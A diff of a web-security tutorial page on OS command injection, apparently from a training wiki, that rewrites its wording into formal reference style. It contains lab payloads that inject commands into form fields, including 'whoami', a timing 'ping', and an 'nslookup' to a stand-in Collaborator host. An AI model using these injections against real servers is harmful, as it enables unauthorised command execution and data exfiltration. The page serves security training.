@@ -1,26 +1,31 @@
-[Home](../README.md) / [All topics](README.md) / Injection
+[Home](../README.md) / [Web security](README.md) / Injection
 
 # OS command injection
 
-| At a glance | |
+| Reference | Details |
 |---|---|
-| **What it means** | Input from a web page is run as a command on the server. |
-| **What can go wrong** | The attacker runs commands on the server. |
-| **Best fix** | Don't run system commands with user input. If you must, allow only fixed values. |
-| **Practice** | 5 labs, step by step |
+| **Summary** | User input is passed to an operating system command and executed on the server. |
+| **Impact** | Command execution on the server and possible full compromise. |
+| **Typical severity** | Critical |
+| **CWE** | [CWE-78](https://cwe.mitre.org/data/definitions/78.html) |
+| **OWASP Top 10 (2025)** | A05 Injection |
+| **Where to test** | Network tools, file conversion, email functions, report generation |
+| **Tools** | Burp Suite, Collaborator, Commix |
+| **Remediation** | Avoid system commands. If one is required, accept only fixed, allowlisted values. |
+| **Practice** | 5 step-by-step labs |
 
-**Go to:** [What it is](#what-it-is) · [Impact](#impact) · [Labs](#labs) · [Command separators](#command-separators) · [Mitigation](#mitigation)
+**On this page:** [Description](#description) · [Impact](#impact) · [Labs](#labs) · [Command separators](#command-separators) · [Mitigation](#mitigation)
 
-## What it is
+## Description
 
 The app passes user input to the operating system without proper checks. An attacker can then run commands and may take over the application and its data.
 
 ## Impact
 
-- The attacker runs commands on the server.
-- All application data can be read or changed.
-- The server becomes a doorway to other internal systems.
-- Malware can be installed.
+- Command execution on the server.
+- Disclosure or modification of all application data.
+- Lateral movement to other internal systems.
+- Installation of malware.
 
 ## Labs
 
@@ -31,7 +36,7 @@ Select a lab to open its steps.
 
 **Goal:** Find out which user the server runs as.
 
-**Method:** The `|` symbol passes control to a second command.
+**Method:** The `|` separator executes a second command.
 
 **Steps**
 
@@ -51,7 +56,7 @@ storeId=1|whoami
 
 **Goal:** Prove that a command ran when nothing is shown.
 
-**Method:** `ping` with a count takes a known time. A slow reply is your proof.
+**Method:** `ping` with a fixed count takes a predictable time, so a delay confirms execution.
 
 **Steps**
 
@@ -72,7 +77,7 @@ email=x||ping+-c+10+127.0.0.1||
 
 **Goal:** Read the result of `whoami`.
 
-**Method:** Save the output in a folder that the website serves, then open the file.
+**Method:** The command output is redirected to a file in a web-accessible folder.
 
 **Steps**
 
@@ -98,7 +103,7 @@ GET /image?filename=output.txt
 
 **Goal:** Make the server contact you.
 
-**Method:** `nslookup` asks for your domain name, and Collaborator records it.
+**Method:** `nslookup` resolves a Collaborator domain, which records the interaction.
 
 **Steps**
 
@@ -117,7 +122,7 @@ email=x||nslookup+x.YOUR-COLLABORATOR||
 
 **Goal:** Receive the output of a command.
 
-**Method:** Backticks run a command first and place its result in the domain name.
+**Method:** Backticks execute a command and insert its output into the domain name.
 
 **Steps**
 
